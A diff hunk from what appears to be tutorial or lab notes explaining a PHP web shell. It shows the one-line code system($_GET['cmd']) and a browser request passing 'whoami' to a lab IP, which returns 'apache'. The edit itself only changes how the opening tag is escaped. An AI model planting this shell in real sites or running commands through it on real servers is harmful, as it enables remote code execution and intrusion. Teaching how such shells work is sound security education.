@@ -7,7 +7,7 @@
 _<_?php and ?_>_ are the opening/closing tags<br> 
 Using the system() function and $_GET[] we can build a php file that executes anything that is passed to the GET function.<br><br>
 _For example..._<br>
-If we write <?php system($_GET['cmd'])?> and we type http://10.0.17.105/php.info?cmd=whoami in a browser(10.0.17.105 being the address of the computer that has the php file on it):<br>
+If we write _<_?php system($_GET['cmd'])?> and we type http://10.0.17.105/php.info?cmd=whoami in a browser(10.0.17.105 being the address of the computer that has the php file on it):<br>
 The browser will write "apache":<br>
 <img width="550" height="107" alt="{E12C3EF6-D4D3-4125-8392-3418F1305ED3}" src="https://github.com/user-attachments/assets/0739f81d-da9d-43c5-a7b2-b3d926ffd099" /><br>
 Another command as an example:<br>
